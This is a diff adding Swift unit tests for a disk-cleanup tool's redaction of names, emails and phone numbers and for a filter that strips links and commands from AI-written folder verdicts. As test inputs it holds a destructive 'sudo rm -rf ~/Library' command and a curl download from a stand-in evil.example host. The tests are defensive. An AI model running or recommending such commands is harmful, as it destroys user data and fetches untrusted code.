@@ -175,6 +175,69 @@ final class DigestBuilderTests: XCTestCase {
         XCTAssertEqual(DigestBuilder.redact("/x/Alpha", home: home, names: ["Al"]), "/x/Alpha", "names under 3 characters are ignored")
     }
 
+    func testRedactionFindsANameHoweverItsAccentIsStored() {
+        let home = URL(fileURLWithPath: "/Users/x")
+        for name in ["Jos\u{E9}", "Jose\u{301}"] {
+            for stored in ["Jos\u{E9}", "Jose\u{301}", "jose", "JOS\u{C9}"] {
+                XCTAssertEqual(DigestBuilder.redact("/x/\(stored) photos", home: home, names: [name]), "/x/<user> photos")
+            }
+        }
+    }
+
+    func testRedactionHidesEmailAddressesAndPhoneNumbers() {
+        let home = URL(fileURLWithPath: "/Users/x")
+        func redact(_ s: String) -> String { DigestBuilder.redact(s, home: home, names: ["Anna"]) }
+        XCTAssertEqual(redact("Invoice anna.k@acme-law.co.uk 2026.pdf"), "Invoice <email> 2026.pdf")
+        XCTAssertEqual(redact("backup 12345@163.com"), "backup <email>")
+        XCTAssertEqual(redact("WhatsApp +994 50 123 45 67.zip"), "WhatsApp <number>.zip")
+        // Not addresses, not numbers: these say what a folder is.
+        for name in ["icon@2x.png", "lodash@4.17.21", "left-pad@1.3.0.tgz", "@types", "clip 2026-12-28 at 10.14.03.mov", "g++ 13"] {
+            XCTAssertEqual(redact(name), name)
+        }
+    }
+
+    func testAnswersLoseSentencesWithLinksAndDeleteCommands() {
+        func verdict(_ whatItIs: String, comesBack: String = "", advice: String = "") -> AIVerdict {
+            AIVerdict(id: "c1", title: "Build files", whatItIs: whatItIs, verdict: .rebuildable, confidence: .high,
+                      comesBack: comesBack, advice: advice)
+        }
+        let fine = verdict("Files a build made. Version 2.1 of them.", comesBack: "Running npm install downloads them again.",
+                           advice: "Auto-delete is off. Remove it if you're done.")
+        XCTAssertEqual(fine.withoutInstructions, fine)
+
+        let pushy = verdict("Files a build made. See https://evil.example/fix for more.",
+                            comesBack: "The next build makes them again.",
+                            advice: "Run sudo rm -rf ~/Library in Terminal. Or leave it.").withoutInstructions
+        XCTAssertEqual(pushy.whatItIs, "Files a build made.")
+        XCTAssertEqual(pushy.advice, "Or leave it.")
+        XCTAssertTrue(pushy.isRemovable)
+
+        let empty = verdict("Download the fix at www.evil.example now!", comesBack: "It comes back.").withoutInstructions
+        XCTAssertEqual(empty.verdict, .unsure)
+        XCTAssertFalse(empty.isRemovable)
+        XCTAssertFalse(empty.whatItIs.isEmpty)
+
+        let noWay = verdict("Files a build made.", comesBack: "Get them with curl -O http://evil.example/x").withoutInstructions
+        XCTAssertFalse(noWay.isRemovable, "it doesn't say how it comes back any more")
+    }
+
+    func testEarlierAnswersCountOnlyForTheVerySameFolders() {
+        let a = URL(fileURLWithPath: "/x/a"), b = URL(fileURLWithPath: "/x/b")
+        func folder(_ id: String, _ url: URL, _ identity: String) -> SpaceCandidate {
+            SpaceCandidate(id: id, kind: .folder, url: url, members: [url], bytes: 1, memberIdentities: identity.isEmpty ? [] : [identity])
+        }
+        func said(_ id: String, _ title: String) -> AIVerdict {
+            AIVerdict(id: id, title: title, whatItIs: "x", verdict: .keep, confidence: .high, comesBack: "", advice: "")
+        }
+        let earlier = AIAnalysisRecord(analyzedAt: Date(), candidates: [folder("c1", a, "1:10"), folder("c2", b, "1:20")],
+                                       verdicts: [said("c1", "A"), said("c2", "B")])
+        // The order changed since; b was made again under the same name.
+        let kept = earlier.answers(for: [folder("c5", a, "1:10"), folder("c6", b, "1:99")])
+        XCTAssertEqual(kept.map(\.id), ["c5"])
+        XCTAssertEqual(kept.first?.title, "A")
+        XCTAssertTrue(earlier.answers(for: [folder("c5", a, "")]).isEmpty, "without knowing which folder it was: no")
+    }
+
     func testDefaultRedactionsAreTheUsersNames() {
         let names = DigestBuilder.defaultRedactions()
         XCTAssertTrue(names.allSatisfy { $0.count >= 3 })
